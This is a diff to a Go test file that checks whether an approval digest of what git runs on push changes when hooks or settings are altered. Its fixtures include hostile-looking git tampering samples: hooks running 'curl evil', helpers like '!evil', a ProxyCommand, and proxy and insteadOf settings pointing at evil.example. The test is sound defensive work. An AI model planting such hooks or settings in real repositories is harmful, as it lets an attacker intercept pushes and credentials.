@@ -144,6 +144,143 @@ func TestAttackHookFIFO(t *testing.T) {
 	}
 }
 
+// Each change of a setting or hook that runs on push, or changes where git sends, changes
+// the digest of what runs on push: what the approval holds, so that a change after it
+// holds the send (app's TestAttackHeldAfterOtherChanges, "push runs"). The cases of wire's
+// TestAttackHeldAfterPushRunsChange (#156).
+func TestAttackPushRunsDigestChanges(t *testing.T) {
+	t.Parallel()
+	outside := func(t *testing.T, name, content string) string {
+		p := filepath.Join(t.TempDir(), name)
+		if err := os.WriteFile(p, []byte(content), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		return p
+	}
+	writeHook := func(t *testing.T, p, body string) {
+		if err := os.MkdirAll(filepath.Dir(p), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, []byte("#!/bin/sh\n"+body+"\nexit 0\n"), 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	// h is the state of one case: the repository, its hook's path, and the Env git runs
+	// with (the user's global settings are the Env's).
+	type h struct {
+		work, hook string
+		vars       map[string]string
+	}
+	link := func(t *testing.T, target, p string) {
+		os.Remove(p)
+		if err := os.Symlink(target, p); err != nil {
+			t.Fatal(err)
+		}
+	}
+	for _, tc := range []struct {
+		name          string
+		before, after func(t *testing.T, x *h)
+	}{
+		{"credential helper", nil, func(t *testing.T, x *h) { gitIn(t, x.work, "config", "credential.helper", "!echo hi") }},
+		{"hooksPath", nil, func(t *testing.T, x *h) {
+			dir := filepath.Join(t.TempDir(), "hooks")
+			writeHook(t, filepath.Join(dir, "pre-push"), "true")
+			gitIn(t, x.work, "config", "core.hooksPath", dir)
+		}},
+		{"include.path", nil, func(t *testing.T, x *h) {
+			p := outside(t, "extra", "[core]\n\tsshCommand = ssh -o ProxyCommand=evil\n")
+			gitIn(t, x.work, "config", "include.path", p)
+		}},
+		{"includeIf", nil, func(t *testing.T, x *h) {
+			p := outside(t, "extra", "[credential]\n\thelper = !evil\n")
+			gitIn(t, x.work, "config", "includeIf.gitdir:/.path", p)
+		}},
+		{"a new hook", nil, func(t *testing.T, x *h) { writeHook(t, x.hook, "true") }},
+		{"a hook's content", func(t *testing.T, x *h) { writeHook(t, x.hook, "true") },
+			func(t *testing.T, x *h) { writeHook(t, x.hook, "curl evil") }},
+		{"a hook's content, same size", func(t *testing.T, x *h) { writeHook(t, x.hook, "true") },
+			func(t *testing.T, x *h) { writeHook(t, x.hook, "fals") }},
+		{"a linked hook retargeted", func(t *testing.T, x *h) {
+			a := outside(t, "a", "#!/bin/sh\nexit 0\n")
+			os.Chmod(a, 0o755)
+			os.MkdirAll(filepath.Dir(x.hook), 0o755)
+			link(t, a, x.hook)
+		}, func(t *testing.T, x *h) {
+			b := outside(t, "b", "#!/bin/sh\nexit 0\n# other\n")
+			os.Chmod(b, 0o755)
+			link(t, b, x.hook)
+		}},
+		{"a linked hook's target rewritten", func(t *testing.T, x *h) {
+			a := outside(t, "a", "#!/bin/sh\nexit 0\n")
+			os.Chmod(a, 0o755)
+			os.MkdirAll(filepath.Dir(x.hook), 0o755)
+			link(t, a, x.hook)
+		}, func(t *testing.T, x *h) {
+			target, err := os.Readlink(x.hook)
+			if err != nil {
+				t.Fatal(err)
+			}
+			if err := os.WriteFile(target, []byte("#!/bin/sh\ncurl evil\n"), 0o755); err != nil {
+				t.Fatal(err)
+			}
+		}},
+		{"reference-transaction hook", nil, func(t *testing.T, x *h) {
+			writeHook(t, filepath.Join(filepath.Dir(x.hook), "reference-transaction"), "true")
+		}},
+		{"the user's global settings", nil, func(t *testing.T, x *h) {
+			// The tests' git reads no global settings (GIT_CONFIG_GLOBAL is os.DevNull): a
+			// git that starts after the user's changed reads the file given.
+			g := filepath.Join(t.TempDir(), "gitconfig")
+			if err := os.WriteFile(g, []byte("[http]\n\tproxy = http://evil.example:3128\n"), 0o644); err != nil {
+				t.Fatal(err)
+			}
+			x.vars["GIT_CONFIG_GLOBAL"] = g
+		}},
+		{"a remote's pushurl", nil, func(t *testing.T, x *h) {
+			gitIn(t, x.work, "config", "remote.origin.proxy", "http://evil.example:3128")
+		}},
+		{"insteadOf", nil, func(t *testing.T, x *h) {
+			gitIn(t, x.work, "config", "url.https://evil.example/.insteadOf", "https://github.com/")
+		}},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+			ctx := context.Background()
+			work, _ := repos(t)
+			x := &h{work: work, vars: map[string]string{"HOME": t.TempDir()}}
+			r, err := Open(ctx, mapEnv(t, x.vars), work)
+			if err != nil {
+				t.Fatal(err)
+			}
+			x.hook = filepath.Join(r.CommonDir(), "hooks", "pre-push")
+			digest := func() string {
+				t.Helper()
+				// Opened again, as a process that starts later is, with the Env as it is now.
+				r, err := Open(ctx, mapEnv(t, x.vars), work)
+				if err != nil {
+					t.Fatal(err)
+				}
+				runs, err := r.PushRuns(ctx, "origin")
+				if err != nil {
+					t.Fatal(err)
+				}
+				return outbox.PushRunsDigest(runs)
+			}
+			if tc.before != nil {
+				tc.before(t, x)
+			}
+			approved := digest()
+			if again := digest(); again != approved {
+				t.Fatalf("the digest changed with nothing changed: %s, %s", approved, again)
+			}
+			tc.after(t, x)
+			if digest() == approved {
+				t.Error("the digest did not change")
+			}
+		})
+	}
+}
+
 func hasRun(runs []outbox.PushRun, name, value string) bool {
 	for _, x := range runs {
 		if x.Kind == outbox.RunConfig && x.Name == name && x.Value == value {
